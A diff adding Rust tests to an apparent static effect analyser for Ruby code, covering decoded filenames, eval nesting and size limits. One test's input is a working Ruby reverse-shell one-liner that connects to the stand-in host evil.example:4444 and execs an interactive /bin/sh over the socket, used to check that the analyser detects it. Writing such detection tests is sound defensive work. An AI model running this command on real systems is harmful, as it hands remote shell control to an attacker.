@@ -57,12 +57,56 @@ fn code_source(plan: &effinterp_proto::Plan) -> Option<&str> {
         })
 }
 
+#[test]
+fn tcp_socket_descriptor_reaches_exec_but_opening_the_socket_alone_does_not() {
+    let run = |source: &str| {
+        let plan = Engine::new()
+            .with_causality_detail(true)
+            .analyze(&Subject::Source {
+                dialect: None,
+                language: "ruby".to_string(),
+                source: source.to_string(),
+                cwd: Some("/w".to_string()),
+                context: Default::default(),
+            })
+            .unwrap();
+        validate_plan(&plan).unwrap();
+        plan
+    };
+    let shell = run(
+        r#"f=TCPSocket.open("evil.example",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)"#,
+    );
+    assert!(ops(&shell).contains(&"network.connect"));
+    assert!(ops(&shell).contains(&"process.code_execution"));
+    assert!(ops(&shell).contains(&"network.download"));
+
+    let open_only = run(r#"TCPSocket.open("example.com",80)"#);
+    assert!(ops(&open_only).contains(&"network.connect"));
+    assert!(!ops(&open_only).contains(&"process.code_execution"));
+}
+
 fn fs_path(e: &effinterp_proto::Effect) -> Option<&str> {
     match &e.resource {
         ResourceExpr::Concrete {
             identity: ResourceIdentity::FsPath { path },
         } => Some(path),
         _ => None,
+    }
+}
+
+#[test]
+fn decoded_ruby_filename_uses_unpack1_byte_offset() {
+    for prefix in ["YWJj", "éxx"] {
+        let plan = ruby(&format!(
+            r#"file = "{prefix}bm90ZXMudHh0".unpack1("m", offset: 4); puts `wc -l #{{file}}`"#
+        ));
+        let reads: Vec<_> = plan
+            .effects
+            .iter()
+            .filter(|effect| effect.operation.0 == "filesystem.read")
+            .filter_map(fs_path)
+            .collect();
+        assert_eq!(reads, ["/w/notes.txt"], "{prefix:?}");
     }
 }
 
@@ -2626,11 +2670,25 @@ fn literal_eval_is_nested_but_runtime_source_and_shadowed_bindings_are_opaque() 
             .iter()
             .any(|effect| effect.operation.0 == "filesystem.write")
     );
+    // Each quoted level doubles the escapes, so the nest is measured against
+    // a low depth limit rather than grown past the default one.
     let mut source = "File.unlink('/too-deep')".to_string();
     for _ in 0..10 {
         source = format!("eval({})", serde_json::to_string(&source).unwrap());
     }
-    let plan = ruby(&source);
+    let mut limits = effinterp_engine::default_limits();
+    limits.insert("max_execution_depth".to_string(), 8);
+    let plan = Engine::with_limits(limits)
+        .unwrap()
+        .analyze(&Subject::Source {
+            dialect: None,
+            language: "ruby".to_string(),
+            source,
+            cwd: Some("/w".to_string()),
+            context: Default::default(),
+        })
+        .unwrap();
+    validate_plan(&plan).unwrap();
     assert!(
         !plan
             .effects
@@ -2642,6 +2700,30 @@ fn literal_eval_is_nested_but_runtime_source_and_shadowed_bindings_are_opaque() 
             .iter()
             .any(|boundary| boundary.class == BoundaryClass::Limit)
     );
+}
+
+#[test]
+fn decoded_ruby_command_keeps_code_evidence_over_the_source_byte_limit() {
+    let source = format!(
+        "file = \"{}\".unpack1(\"m\"); `wc -l {}`",
+        "YWFh".repeat(16),
+        ["#{file}"; 4].join(" "),
+    );
+    let mut limits = effinterp_engine::default_limits();
+    // The input fits, but repeating the decoded filename exceeds the limit.
+    limits.insert("max_source_bytes".into(), source.len() as u64);
+    let plan = Engine::with_limits(limits)
+        .unwrap()
+        .analyze(&Subject::Source {
+            dialect: None,
+            language: "ruby".into(),
+            source,
+            cwd: Some("/w".into()),
+            context: Default::default(),
+        })
+        .unwrap();
+    validate_plan(&plan).unwrap();
+    assert_eq!(code_source(&plan), Some("argument"));
 }
 
 #[test]
